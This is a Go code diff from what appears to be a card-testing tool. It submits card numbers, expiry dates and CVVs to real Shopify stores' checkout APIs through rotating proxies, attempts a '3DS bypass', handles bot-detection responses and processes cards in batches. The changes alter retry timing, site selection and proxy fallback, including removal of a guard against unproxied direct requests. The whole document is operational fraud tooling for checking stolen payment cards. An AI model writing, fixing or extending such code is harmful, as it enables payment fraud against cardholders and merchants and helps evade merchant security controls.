@@ -2011,9 +2011,9 @@ func pickSiteFromPool(pool map[string]SiteInfo, tried map[string]bool, maxPrice 
 		strict = append(strict, cand)
 	}
 
-	chosen := siteChooseWeighted(strict, len(strict))
+	chosen := siteChooseWeighted(strict, len(pool))
 	if chosen == "" {
-		chosen = siteChooseWeighted(relaxed, len(relaxed))
+		chosen = siteChooseWeighted(relaxed, len(pool))
 	}
 	if chosen == "" {
 		return ""
@@ -2262,7 +2262,7 @@ func fetchProductsWith(ctx context.Context, domain, proxyStr string, uap UAProfi
 			markProxyBadIfFault(proxyURL, fetchErr)
 		}
 	}
-	if (fetchErr != nil || products == nil) && (proxyURL == "" || cfg.AllowDirect) {
+	if fetchErr != nil || products == nil {
 		products, fetchErr = tryFetch("")
 	}
 	if fetchErr != nil {
@@ -2412,7 +2412,7 @@ func fetchProductsPhysicalWith(ctx context.Context, domain, proxyStr string, uap
 	if proxyURL != "" {
 		prods2, _ = tryFetch2(proxyURL)
 	}
-	if len(prods2) == 0 && (proxyURL == "" || cfg.AllowDirect) {
+	if len(prods2) == 0 {
 		prods2, _ = tryFetch2("")
 	}
 	var bestPrice float64 = -1
@@ -2644,14 +2644,10 @@ func pollReceiptStage(ctx context.Context, client browserClient, gqlURL string, 
 // A terminal verdict is returned as-is; a receipt that is still processing is
 // reported as non-final so the caller polls again.
 func pollClassifyBody(ctx context.Context, client browserClient, gqlURL string, gqlHeaders map[string]string, pollBody map[string]interface{}, pollText, gateway, totalPrice, currency string) pollVerdict {
-	// A top-level GraphQL error must not discard a usable receipt (partial
-	// resolver errors are common while the receipt is still processing).
-	if top := apiCheckTopLevelErrors(pollText); top != "" && pollReceiptMap(pollText) == nil {
+	// Top-level GraphQL errors are definitive: not a connection problem.
+	if top := apiCheckTopLevelErrors(pollText); top != "" {
 		if apiIsBotDetect(top) {
 			return pollVerdict{Final: true, Result: botBlockResult(top, gateway, totalPrice, currency)}
-		}
-		if submitThrottleCodes[normalizeStatusCode(top)] {
-			return pollVerdict{Delay: pollRetryDelay}
 		}
 		return pollVerdict{Final: true, Result: CheckResult{Success: false, Response: pollDisplay(top), Code: rawCodeValue(top), Gateway: gateway, Price: totalPrice, Currency: currency}}
 	}
@@ -2712,12 +2708,6 @@ func pollFailedVerdict(out pollOutcome, gateway, totalPrice, currency string) po
 	// is a decline, so no code is invented when Shopify named none.
 	code := rawCodeValue(out.Code)
 	res := CheckResult{Success: false, Response: pollDisplay(code), Code: code, Gateway: gateway, Price: totalPrice, Currency: currency}
-	if out.Retry && out.RType == "FailedReceipt" {
-		// A failed receipt with a never-declined/generic/missing code will
-		// not resolve by polling the same receipt: return a terminal,
-		// retryable result so the caller tries another site.
-		return pollVerdict{Final: true, Result: CheckResult{Success: false, Response: "Change Proxy or Site", Code: code, Gateway: gateway, Price: totalPrice, Currency: currency}}
-	}
 	if out.Retry {
 		// A retryable failure: the receipt can still resolve, so the caller
 		// polls again instead of reporting a verdict.
@@ -2796,10 +2786,8 @@ func pollStageAction(ctx context.Context, client browserClient, gqlURL string, g
 					return pollVerdict{Final: true, Result: opsAbortResult(ctx, gateway, totalPrice, currency)}
 				}
 				_, followText, followErr := doGQLRequest(ctx, client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBody)
-				followRType := ""
 				if followErr == nil {
 					follow := pollReceipt(followText)
-					followRType = follow.RType
 					if follow.Charge {
 						totalPrice, currency = pollReceiptAmounts(followText, totalPrice, currency)
 						return pollVerdict{Final: true, Result: CheckResult{Success: true, Response: "ORDER_PLACED", Code: poll3DSBypassed, Gateway: gateway, Price: totalPrice, Currency: currency}}
@@ -2811,11 +2799,6 @@ func pollStageAction(ctx context.Context, client browserClient, gqlURL string, g
 					// The card budget ended while the follow-up poll
 					// ran: no OTP verdict is invented from an abort.
 					return pollVerdict{Final: true, Result: opsAbortResult(ctx, gateway, totalPrice, currency)}
-				}
-				if followRType == "" || followRType == "ProcessingReceipt" || followRType == "WaitingReceipt" {
-					// Frictionless 3DS accepted, receipt still settling:
-					// keep polling instead of abandoning as OTP_REQUIRED.
-					return pollVerdict{Delay: pollRetryDelay}
 				}
 				// The receipt did not advance yet: the challenge
 				// is still pending.
@@ -2877,17 +2860,6 @@ func attempt3DSBypass(ctx context.Context, client browserClient, offsiteURL stri
 	defer resp.Body.Close()
 	rb, _ := io.ReadAll(resp.Body)
 	return resp.StatusCode, resp.Header.Get("content-type"), string(rb), nil
-}
-
-// retryBudgetLeft returns the remaining card deadline, or a small default
-// when the context carries no deadline. Retries only start when enough time
-// remains to finish another attempt.
-func retryBudgetLeft(ctx context.Context) time.Duration {
-	dl, ok := ctx.Deadline()
-	if !ok {
-		return 10 * time.Second
-	}
-	return time.Until(dl)
 }
 
 // processCard is the public entry point - no product override, triedDigital=false.
@@ -3172,8 +3144,6 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 				if ok2 {
 					// keep the no-proxy client for the rest of the flow
 					client = clientNP2
-					proxyURL = ""
-					proxyStr = ""
 					return ok2, st2, err2
 				}
 				c = cOld // restore original client
@@ -3186,8 +3156,6 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 						variantID = freshProd.VariantID
 						requiresShipping = freshProd.RequiresShipping
 						client = clientNP2
-						proxyURL = ""
-						proxyStr = ""
 					}
 					return ok3, st3, err3
 				}
@@ -3234,8 +3202,6 @@ func processCardTraced(ctx context.Context, cc, mes, ano, cvv, siteURL string, p
 			cartOK, cartStatus, cartErr = doCartAdd(clientNP, variantID)
 			if cartOK {
 				client = clientNP // use the no-proxy client going forward
-				proxyURL = ""
-				proxyStr = ""
 			}
 		}
 	}
@@ -6524,6 +6490,7 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
 		// later attempt never lands back on a dead site.
 		tried := make(map[string]bool)
 		usedSite := pinnedSite // "" when auto-picking
+		started := time.Now()
 		for attempt := 0; attempt <= maxRetries; attempt++ {
 			// No new site attempt on a spent budget: the handler already
 			// answered CARD_DECLINED for this card.
@@ -6535,7 +6502,7 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
 			}
 			// Leave room to wrap up before the 25s handler deadline: never
 			// start another full attempt when the budget is already spent.
-			if attempt > 0 && retryBudgetLeft(ctx) < 12*time.Second {
+			if attempt > 0 && time.Since(started) > 18*time.Second {
 				log.Printf("[retry] card budget spent - returning last result reason=%q code=%q", res.Response, res.Code)
 				break
 			}
@@ -6726,6 +6693,7 @@ func handleBatch(w http.ResponseWriter, r *http.Request) {
 			tried := make(map[string]bool)
 			usedSiteBatch := pinnedSite // "" when auto-picking
 			var res CheckResult
+			started := time.Now()
 			for attempt := 0; attempt <= maxRetries; attempt++ {
 				// The card budget ended: stop instead of starting another site.
 				if ctx.Err() != nil {
@@ -6734,7 +6702,7 @@ func handleBatch(w http.ResponseWriter, r *http.Request) {
 					}
 					break
 				}
-				if attempt > 0 && retryBudgetLeft(ctx) < 12*time.Second {
+				if attempt > 0 && time.Since(started) > 18*time.Second {
 					log.Printf("[retry] card budget spent - returning last result reason=%q code=%q", res.Response, res.Code)
 					break
 				}
